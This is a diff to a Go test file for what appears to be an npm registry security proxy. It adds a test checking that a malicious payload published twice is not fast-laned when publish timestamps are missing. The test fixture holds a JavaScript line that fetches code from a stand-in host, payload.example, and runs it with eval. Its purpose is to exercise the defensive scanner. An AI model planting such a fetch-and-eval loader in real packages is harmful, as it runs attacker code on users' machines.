@@ -13,8 +13,8 @@ import (
 )
 
 type timedVersion struct {
-	tgz         []byte // nil makes the tarball download fail with 404
-	publishedAt time.Time
+	tgz         []byte    // nil makes the tarball download fail with 404
+	publishedAt time.Time // zero leaves the version out of the time map
 }
 
 // newTimedRegistry serves a single package with a full packument, including the
@@ -35,7 +35,9 @@ func newTimedRegistry(t *testing.T, pkg, latest string, versions map[string]time
 						"integrity": sriSHA512(tv.tgz),
 					},
 				}
-				times[v] = tv.publishedAt.UTC().Format(time.RFC3339)
+				if !tv.publishedAt.IsZero() {
+					times[v] = tv.publishedAt.UTC().Format(time.RFC3339)
+				}
 			}
 			_ = json.NewEncoder(w).Encode(map[string]any{
 				"name":      pkg,
@@ -61,16 +63,26 @@ func newTimedRegistry(t *testing.T, pkg, latest string, versions map[string]time
 // returns the decision header.
 func coldDecision(t *testing.T, upstream, pkg, version string) string {
 	t.Helper()
+	return coldDecisionWith(t, upstream, pkg, version, nil)
+}
+
+// coldDecisionWith is coldDecision with a hook to adjust the proxy config.
+func coldDecisionWith(t *testing.T, upstream, pkg, version string, tweak func(*Config)) string {
+	t.Helper()
 	st, err := store.New(t.TempDir())
 	if err != nil {
 		t.Fatal(err)
 	}
-	srv, err := NewServer(Config{
+	cfg := Config{
 		UpstreamURL:          upstream,
 		Store:                st,
 		FailMode:             FailClosed,
 		AllowPrivateUpstream: true,
-	})
+	}
+	if tweak != nil {
+		tweak(&cfg)
+	}
+	srv, err := NewServer(cfg)
 	if err != nil {
 		t.Fatal(err)
 	}
@@ -192,5 +204,30 @@ func TestDoublePublishWithUnavailableAnchorStillNotFastLaned(t *testing.T) {
 	})
 	if got := coldDecision(t, reg.URL, pkg, "1.0.2"); got == string(model.DecisionAllowFastLane) {
 		t.Fatalf("repeated payload fast-laned when the clean anchor's tarball was unavailable")
+	}
+}
+
+// TestDoublePublishWithoutTimestampsWhenAllowed pins what the young-predecessor
+// check covers when missing publish timestamps are allowed and the registry
+// sends no time map: with no ages, the anchor is the next older release, which
+// still catches a payload published twice in a row. A third copy can supply
+// its own anchor in this mode; the default mode, which requires timestamps,
+// does not have that gap.
+func TestDoublePublishWithoutTimestampsWhenAllowed(t *testing.T) {
+	pkg := "no-time-dbl"
+	payload := `fetch("https://payload.example/stage2.js").then(r => r.text()).then(src => eval(src)); module.exports = (x) => x + %d;`
+	reg := newTimedRegistry(t, pkg, "1.0.2", map[string]timedVersion{
+		"1.0.0": {tgz: buildTestTarball(t, pkg, "1.0.0", nil, map[string]string{"index.js": "module.exports = (x) => x + 1;\n"})},
+		"1.0.1": {tgz: buildTestTarball(t, pkg, "1.0.1", nil, map[string]string{"index.js": fmt.Sprintf(payload, 1)})},
+		"1.0.2": {tgz: buildTestTarball(t, pkg, "1.0.2", nil, map[string]string{"index.js": fmt.Sprintf(payload, 2)})},
+	})
+	allowMissing := func(c *Config) { c.AllowMissingPublishTimestamps = true }
+	direct := coldDecisionWith(t, reg.URL, pkg, "1.0.1", allowMissing)
+	laundered := coldDecisionWith(t, reg.URL, pkg, "1.0.2", allowMissing)
+	if laundered == string(model.DecisionAllowFastLane) {
+		t.Fatalf("double publish fast-laned with missing timestamps allowed (direct 1.0.1 gets %s)", direct)
+	}
+	if laundered != direct {
+		t.Fatalf("1.0.2 verdict %s differs from direct 1.0.1 verdict %s", laundered, direct)
 	}
 }
